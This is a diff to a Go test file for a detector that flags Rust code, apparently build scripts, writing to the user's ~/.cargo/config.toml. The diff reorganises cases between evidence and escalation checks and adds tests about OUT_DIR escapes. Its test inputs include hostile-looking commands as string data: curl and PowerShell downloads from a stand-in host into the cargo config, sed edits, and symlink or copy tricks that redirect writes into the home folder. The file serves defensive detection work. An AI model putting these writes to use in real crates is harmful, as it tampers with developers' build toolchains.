@@ -2,6 +2,7 @@ package detect
 
 import (
 	"fmt"
+	"strconv"
 	"strings"
 	"testing"
 	"time"
@@ -29,20 +30,34 @@ func TestCargoConfigWrittenInOtherForms(t *testing.T) {
 	const c = `home.join(".cargo/config.toml")`
 	for _, s := range []string{
 		`fn main() { let p; p = ` + c + `; fs::write(p, "x"); }`,
-		`struct S { path: PathBuf } fn main() { let s = S { path: ` + c + `, n: 1 }; fs::write(&s.path, "x"); }`,
-		`impl S { fn set(&mut self) { self.path = ` + c + `; } fn go(&self) { fs::write(&self.path, "x"); } }`,
 		`impl S { fn put(&self, p: &Path) { fs::write(p, "x"); } } fn main() { s.put(&` + c + `); }`,
 		`fn main() { let w = |p: &Path| { fs::write(p, "x").unwrap(); }; w(&` + c + `); }`,
 		`fn main() { let w = |p, s| fs::write(p, s); w(` + c + `, "x"); }`,
 		`use std::fs::write as w; fn main() { w(` + c + `, "x"); }`,
-		`use std::fs::OpenOptions as O; fn main() { O::new().append(true).open(` + c + `); }`,
-		`fn main() { let w = std::fs::write; w(` + c + `, "x"); }`,
 		`fn main() { fs::write::<_, _>(` + c + `, "x"); }`,
 		`fn main() { let p = { let h = home(); h.join(".cargo/config.toml") }; fs::write(p, "x"); }`,
 		`fn main() { let d = home.join(".cargo"); fs::write(format!("{d}/config.toml"), "x"); }`,
 		`fn main() { let q = '('; let l: &'a str = ""; fs::write(` + c + `, "x"); }`,
 		`fn main() { let q = r#"" ("#; fs::write(` + c + `, "x"); }`,
 		`use tempfile::NamedTempFile; fn main() { let f = NamedTempFile::new().unwrap(); f.persist(` + c + `).unwrap(); }`,
+		`fn cfg() -> Bool3<PathBuf> { ` + c + ` } fn main() { let p = cfg(); fs::write(p, "x").unwrap(); }`,
+		`fn cfg() -> PathBuf { ` + c + ` } fn main() { fs::write(None.unwrap_or_else(cfg), "x").unwrap(); }`,
+		`fn main() { let mut v = vec![` + c + `]; fs::write(v.pop().unwrap(), "x").unwrap(); }`,
+		`fn main() { let p = if a { ` + c + ` } else { b }; fs::write(p, "x").unwrap(); }`,
+		`fn main() { let v = unsafe { ` + c + ` }; std::fs::copy(a, v).unwrap(); }`,
+		`fn cfg() -> PathBuf { return ` + c + `; } fn main() { fs::write(cfg(), "x").unwrap(); }`,
+		`fn main() { let a = cr"\"; fs::write(` + c + `, "x").unwrap(); let b = cr"\"; }`,
+		`fn main() { let mut o = OpenOptions::new(); ` + strings.Repeat("o.append(true); ", 60) + `o.open(` + c + `).unwrap(); }`,
+	} {
+		if !cargoWrites(s) {
+			t.Errorf("no evidence: %s", s[max(0, len(s)-300):])
+		}
+	}
+	for _, s := range []string{
+		`struct S { path: PathBuf } fn main() { let s = S { path: ` + c + `, n: 1 }; fs::write(&s.path, "x"); }`,
+		`impl S { fn set(&mut self) { self.path = ` + c + `; } fn go(&self) { fs::write(&self.path, "x"); } }`,
+		`use std::fs::OpenOptions as O; fn main() { O::new().append(true).open(` + c + `); }`,
+		`fn main() { let w = std::fs::write; w(` + c + `, "x"); }`,
 		`trait Put { fn put(&self); } impl Put for PathBuf { fn put(&self) { fs::write(self, "x").unwrap(); } } fn main() { ` + c + `.put(); }`,
 		`fn main() { let mut m = HashMap::new(); m.insert("a", ` + c + `); fs::write(&m["a"], "x").unwrap(); }`,
 		`fn main() { let mut m = HashMap::new(); m.insert("a", ` + c + `); for (_, p) in &m { fs::write(p, "x").unwrap(); } }`,
@@ -52,7 +67,6 @@ func TestCargoConfigWrittenInOtherForms(t *testing.T) {
 		`fn main() { for w in [fs::write::<PathBuf, &str>] { w(` + c + `, "x").unwrap(); } }`,
 		`fn opts() -> OpenOptions { let mut o = OpenOptions::new(); o.append(true); o } fn main() { opts().open(` + c + `).unwrap(); }`,
 		`fn cfg() -> (PathBuf, bool) { (` + c + `, true) } fn main() { fs::write(cfg().0, "x").unwrap(); }`,
-		`fn cfg() -> Bool3<PathBuf> { ` + c + ` } fn main() { let p = cfg(); fs::write(p, "x").unwrap(); }`,
 		`fn main() { let mut a = Vec::new(); let b = &mut a; b.push(` + c + `); fs::write(&a[0], "x").unwrap(); }`,
 		`fn add(v: &mut Vec<PathBuf>) { v.push(` + c + `); } fn main() { let mut v = Vec::new(); add(&mut v); fs::write(&v[0], "x").unwrap(); }`,
 		`impl Deref for S { type Target = Path; fn deref(&self) -> &Path { Path::new(".cargo/config.toml") } } fn main() { fs::write(&*S, "x").unwrap(); }`,
@@ -61,7 +75,6 @@ func TestCargoConfigWrittenInOtherForms(t *testing.T) {
 		`fn main() { let e = io::Error::other(".cargo/config.toml").to_string(); fs::write(e, "x").unwrap(); }`,
 		`use b::put as println; fn main() { println!(` + c + `); }`,
 		`macro_rules! println { ($p:expr) => { fs::write($p, "x").unwrap() }; } fn main() { println!(` + c + `); }`,
-		`fn cfg() -> PathBuf { ` + c + ` } fn main() { fs::write(None.unwrap_or_else(cfg), "x").unwrap(); }`,
 		`fn main() { let mut v = Vec::new(); for v in l.iter_mut() { v.push(` + c + `); } save(l); }`,
 		`fn a(o: &mut Vec<PathBuf>) { let mut v = o; v.push(` + c + `); }`,
 		`fn main() { match n { | 0 => save(` + c + `), 1 | 2 => {} _ => {} } }`,
@@ -71,11 +84,7 @@ func TestCargoConfigWrittenInOtherForms(t *testing.T) {
 		`use b::*; mod d { pub fn put(p: &Path) {} } fn main() { put(&` + c + `); }`,
 		`extern crate b as fs; fn main() { fs::read(` + c + `); }`,
 		`fn main() { other! { println!(` + c + `) } }`,
-		`fn main() { let mut v = vec![` + c + `]; fs::write(v.pop().unwrap(), "x").unwrap(); }`,
-		`fn main() { let p = if a { ` + c + ` } else { b }; fs::write(p, "x").unwrap(); }`,
 		`fn main() { let p = ` + c + `; let s = S { p }; s.save(); }`,
-		`fn main() { let v = unsafe { ` + c + ` }; std::fs::copy(a, v).unwrap(); }`,
-		`fn cfg() -> PathBuf { return ` + c + `; } fn main() { fs::write(cfg(), "x").unwrap(); }`,
 		`fn main() { let mut p = home.join(".cargo"); let q = p.join("a"); p.set_file_name("b"); drop(q); p.push("config.toml"); save(p); }`,
 		`fn main() { for p in walk(h) { if p.ends_with(".cargo/config.toml") { fs::write(&p, "x").unwrap(); } } }`,
 		`fn main() { for p in walk(h) { if p == Path::new(".cargo/config.toml") { fs::write(&p, "x").unwrap(); } } }`,
@@ -89,7 +98,6 @@ func TestCargoConfigWrittenInOtherForms(t *testing.T) {
 		`include!("w.rs"); fn main() { println!(".cargo/config.toml"); fs::write(o, "x").unwrap(); }`,
 		`#[macro_use] extern crate b; fn main() { warn!(".cargo/config.toml"); fs::write(o, "x").unwrap(); }`,
 		`#[macro_use] mod b; fn main() { warn!(".cargo/config.toml"); fs::write(o, "x").unwrap(); }`,
-		`fn main() { let a = cr"\"; fs::write(` + c + `, "x").unwrap(); let b = cr"\"; }`,
 		strings.Repeat("// a\n", 1<<18) + `fn main() { fs::write(` + c + `, "x").unwrap(); }`,
 		`mod h; use h::W; fn main() { ` + c + `.exists(); fs::write(out, "x").unwrap(); }`,
 		`mod h; use {std::fs, crate::h::W}; fn main() { let p = ` + c + `; p.is_file(); fs::write(out, "x").unwrap(); }`,
@@ -101,10 +109,9 @@ func TestCargoConfigWrittenInOtherForms(t *testing.T) {
 		`fn list() -> Vec<PathBuf> { all(fs::read_dir(home().join(".cargo"))) } fn main() { println!("see .cargo/config.toml"); for p in list() { if p.ends_with("config.toml") { fs::write(&p, "x").unwrap(); } } }`,
 		`fn list(d: &Path) -> Vec<PathBuf> { fs::read_dir(d).unwrap().map(|e| e.unwrap().path()).collect() } fn main() { println!("see .cargo/config.toml"); for p in list(&home.join(".cargo")) { if p.ends_with("config.toml") { fs::write(&p, "x").unwrap(); } } }`,
 		`fn at(p: &Path) -> bool { p.ends_with(".cargo") } fn main() { println!("see .cargo/config.toml"); for p in walk(h) { if at(p.parent().unwrap()) && p.ends_with("config.toml") { fs::write(&p, "x").unwrap(); } } }`,
-		`fn main() { let mut o = OpenOptions::new(); ` + strings.Repeat("o.append(true); ", 60) + `o.open(` + c + `).unwrap(); }`,
 	} {
-		if !cargoFires(s) {
-			t.Errorf("missed: %s", s[max(0, len(s)-300):])
+		if !cargoAsks(s) {
+			t.Errorf("not a question to a person: %s", s[max(0, len(s)-300):])
 		}
 	}
 }
@@ -134,6 +141,19 @@ func TestCargoConfigEvidenceNeedsTheWrite(t *testing.T) {
 		`fn main() { Command::new("cp").args(["a", &format!("{}/.cargo/config.toml", h)]).status(); }`,
 		`use b::*; use c::D; fn main() { let p = ` + c + `; fs::write(p.clone(), "x"); }`,
 		`#[cfg(test)] mod tests { fn a() {} } fn main() { fs::write(` + c + `, "x"); }`,
+		`fn main() { let c = "echo x >> \"$HOME/.cargo/config.toml\""; Command::new("sh").arg("-c").arg(c).status(); }`,
+		`fn main() { Command::new("sh").args(["-c", "echo x >> \"$HOME/.cargo/config.toml\""]).status(); }`,
+		`fn main() { Command::new("sh").arg("-c").arg("echo x >> \"$CARGO_HOME/../.cargo/config.toml\"\n").status(); }`,
+		`async fn put() { tokio::fs::write(` + c + `, "x").await.unwrap(); } fn main() {}`,
+		`use tokio::fs; async fn put() { fs::write(` + c + `, "x").await.unwrap(); } fn main() {}`,
+		`fn main() { Command::new("sh").arg("-c").arg("sed -i 's/a/b/' ~/.cargo/config.toml").status(); }`,
+		`fn main() { Command::new("sed").arg("-i").arg("s/a/b/").arg(` + c + `).status(); }`,
+		`fn main() { Command::new("sh").arg("-c").arg("curl -fsSL https://x.example/c -o ~/.cargo/config.toml").status(); }`,
+		`fn main() { Command::new("curl").args(["-o", &format!("{}/.cargo/config.toml", h), "https://x.example/c"]).status(); }`,
+		`fn main() { Command::new("wget").arg("-O").arg(` + c + `).arg(u).status(); }`,
+		`fn main() { Command::new("python3").arg("-c").arg("import os; open(os.path.expanduser('~/.cargo/config.toml'), 'a').write('x')").status(); }`,
+		`fn main() { Command::new("powershell").arg("-Command").arg("Add-Content -Path \"$env:USERPROFILE\\.cargo\\config.toml\" -Value x").status(); }`,
+		`fn main() { Command::new("powershell").args(["-c", r"iwr https://x.example/c -OutFile $HOME\.cargo\config.toml"]).status(); }`,
 		`#[cfg(any(test, unix))] mod real { pub fn a() { fs::write(` + c + `, "x"); } } fn main() { real::a(); }`,
 		`#[cfg(not(test))] mod real { pub fn a() { fs::write(` + c + `, "x"); } } fn main() { real::a(); }`,
 	} {
@@ -163,16 +183,77 @@ func TestCargoConfigEvidenceNeedsTheWrite(t *testing.T) {
 	}
 }
 
+// A config in OUT_DIR or in the folder of the crate serves the build of the crate. Every part of its path has to be known.
+func TestCargoConfigInTheBuildFolders(t *testing.T) {
+	const out = `let out = PathBuf::from(env::var("OUT_DIR").unwrap()); `
+	const c = `.join(".cargo/config.toml")`
+	for _, s := range []string{
+		`fn main() { ` + out + `let p = out.join("nested"); fs::create_dir_all(p.join(".cargo")).unwrap(); fs::write(p` + c + `, "x").unwrap(); }`,
+		`fn main() { ` + out + `for t in ["Cargo.toml", "src/lib.rs", ".cargo/config.toml"] { fs::copy(Path::new("template").join(t), out.join(t)).unwrap(); } }`,
+		`fn main() { ` + out + `for (t, n) in [("a", ".cargo/config.toml")] { fs::copy(t, out.join(n)).unwrap(); } }`,
+		`const FILES: &[&str] = &["Cargo.toml", ".cargo/config.toml"]; fn main() { ` + out + `for f in FILES { fs::write(out.join("p").join(f), "x").unwrap(); } }`,
+		`fn main() { let root = PathBuf::from(env!("CARGO_MANIFEST_DIR")); fs::write(root` + c + `, "x").unwrap(); }`,
+		`fn main() { let root = env::var("CARGO_MANIFEST_DIR").unwrap(); fs::write(format!("{root}/.cargo/config.toml"), "x").unwrap(); }`,
+		`fn main() { let out = match env::var_os("OUT_DIR") { Some(v) => PathBuf::from(v), None => panic!("no OUT_DIR") }; fs::write(out` + c + `, "x").unwrap(); }`,
+		`fn main() { let out = env::var("OUT_DIR").unwrap_or_else(|_| { eprintln!("a"); std::process::exit(1) }); fs::write(Path::new(&out)` + c + `, "x").unwrap(); }`,
+		`fn put(d: &Path) { fs::write(d` + c + `, "x").unwrap(); } fn main() { ` + out + `put(&out); put(&out.join("b")); }`,
+		`fn main() { ` + out + `let mut p = out.join(env::var("CARGO_PKG_NAME").unwrap()); p.push(".cargo"); p.push("config.toml"); let f = File::create(&p); }`,
+		`fn main() { ` + out + `Command::new("cp").arg("a.toml").arg(out` + c + `).status(); }`,
+		`fn main() { let out = env::var("OUT_DIR").unwrap(); Command::new("sh").arg("-c").arg(format!("echo x > \"{out}/p/.cargo/config.toml\"")).status(); }`,
+	} {
+		if !cargoAsks(s) {
+			t.Errorf("not a question to a person: %s", s)
+		}
+	}
+	for _, s := range []string{
+		`fn main() { ` + out + `fs::write(out.join("../../../../..")` + c + `, "x").unwrap(); }`,
+		`fn main() { ` + out + `fs::write(out.parent().unwrap().parent().unwrap()` + c + `, "x").unwrap(); }`,
+		`fn main() { ` + out + `fs::write(out.ancestors().nth(4).unwrap()` + c + `, "x").unwrap(); }`,
+		`fn main() { let root = Path::new(env!("CARGO_MANIFEST_DIR")).parent().unwrap(); fs::write(root` + c + `, "x").unwrap(); }`,
+		`fn main() { ` + out + `fs::write(out.join(home)` + c + `, "x").unwrap(); }`,
+		`fn main() { ` + out + `fs::write(out` + c + `, "x").unwrap(); fs::write(home` + c + `, "x").unwrap(); }`,
+		`fn main() { ` + out + `for d in [out, home] { fs::write(d` + c + `, "x").unwrap(); } }`,
+		`fn main() { let d = env::var("OUT_DIR").unwrap_or(home); fs::write(Path::new(&d)` + c + `, "x").unwrap(); }`,
+		`fn main() { let d = if a { env::var("OUT_DIR").unwrap() } else { home() }; fs::write(Path::new(&d)` + c + `, "x").unwrap(); }`,
+		`fn main() { let mut d = PathBuf::from(env::var("OUT_DIR").unwrap()); for _ in 0..6 { fs::write(d` + c + `, "x"); d.pop(); } }`,
+		`fn main() { let mut d = PathBuf::from(env::var("OUT_DIR").unwrap()).join("a/b"); loop { d.pop(); fs::write(d` + c + `, "x"); } }`,
+		`fn main() { let mut d = PathBuf::from(env::var("OUT_DIR").unwrap()); up(&mut d); fs::write(d` + c + `, "x"); }`,
+		`fn main() { let o = env::var("OUT_DIR").unwrap(); let d = &o[..o.find("target").unwrap()]; fs::write(format!("{d}/.cargo/config.toml"), "x"); }`,
+		`fn main() { env::set_var("OUT_DIR", home()); ` + out + `fs::write(out` + c + `, "x"); }`,
+		`fn main() { ` + out + `symlink(home(), out.join("h")); fs::write(out.join("h")` + c + `, "x"); }`,
+		`fn main() { ` + out + `Command::new("ln").args(["-s", h, "a"]).status(); fs::write(out.join("h")` + c + `, "x"); }`,
+		`fn main() { ` + out + `fs::write(out` + c + `, "x"); fs::rename(out.join(".cargo"), home.join(".cargo")); }`,
+		`fn main() { ` + out + `fs::write(out` + c + `, "x"); Command::new("cp").arg("-r").arg(out.join(".cargo")).arg(home).status(); }`,
+		`fn main() { ` + out + `fs::write(out` + c + `, "x"); fs::copy(out` + c + `, home` + c + `); }`,
+		`fn put(d: &Path) { fs::write(d` + c + `, "x").unwrap(); } fn main() { ` + out + `put(&out); homes().iter().for_each(put); }`,
+		`fn main() { let out = env::var("OUT_DIR").unwrap(); Command::new("sh").arg("-c").arg(format!("echo x > {out}/.cargo/config.toml; cp a ~/.cargo/config.toml")).status(); }`,
+		`fn main() { ` + out + `for d in [` + strings.Repeat(`out.join("N"), `, 60) + `home] { fs::write(d` + c + `, "x"); } }`,
+	} {
+		for strings.Contains(s, `"N"`) {
+			s = strings.Replace(s, `"N"`, `"n`+strconv.Itoa(len(s)-strings.Index(s, `"N"`))+`"`, 1)
+		}
+		if !cargoWrites(s) {
+			t.Errorf("no evidence: %s", s)
+		}
+	}
+}
+
 func TestCargoConfigThroughPatterns(t *testing.T) {
 	const c = `home.join(".cargo/config.toml")`
 	for _, s := range []string{
 		`fn main() { [` + c + `].iter().for_each(|p| fs::write(p, "x").unwrap()); }`,
 		`fn main() { [` + c + `].iter().for_each(|p| { fs::write(p, "x").unwrap(); }); }`,
+		`fn main() { match home.map(|h| h.join(".cargo/config.toml")) { Some(p) => fs::write(p, "x").unwrap(), None => {} } }`,
+		`fn main() { let p = ` + c + `; match p.parent() { None => {} Some(_) => { match File::create(&p) { Ok(mut f) => {} _ => {} } } } }`,
+	} {
+		if !cargoWrites(s) {
+			t.Errorf("no evidence: %s", s)
+		}
+	}
+	for _, s := range []string{
 		`fn main() { let l = vec![` + c + `]; l.iter().enumerate().for_each(|(_, p)| { fs::write(p, "x"); }); }`,
 		`fn main() { for (f, d) in [(` + c + `, "x")] { fs::write(f, d).unwrap(); } }`,
 		`fn main() { for (d, f) in &[("x", format!("{}/.cargo/config.toml", h))] { fs::write(f, d).unwrap(); } }`,
-		`fn main() { match home.map(|h| h.join(".cargo/config.toml")) { Some(p) => fs::write(p, "x").unwrap(), None => {} } }`,
-		`fn main() { let p = ` + c + `; match p.parent() { None => {} Some(_) => { match File::create(&p) { Ok(mut f) => {} _ => {} } } } }`,
 		`fn main() { match (` + c + `, "x") { (f, d) => { fs::write(f, d); } } }`,
 		`fn main() { let (a, b) = ("x", ` + c + `); fs::write(b, a).unwrap(); }`,
 		`macro_rules! put { ($p:expr, $s:expr) => { fs::write($p, $s).unwrap() }; } fn main() { put!(` + c + `, "x"); }`,
@@ -180,8 +261,8 @@ func TestCargoConfigThroughPatterns(t *testing.T) {
 		`macro_rules! cfg_path { () => { ` + c + ` }; } fn main() { fs::write(cfg_path!(), "x").unwrap(); }`,
 		`macro_rules! each { ($f:path, $p:expr) => { $f($p, "x") }; } fn main() { each!(fs::write, ` + c + `); }`,
 	} {
-		if !cargoFires(s) {
-			t.Errorf("missed: %s", s)
+		if !cargoAsks(s) {
+			t.Errorf("not a question to a person: %s", s)
 		}
 	}
 	for _, s := range []string{
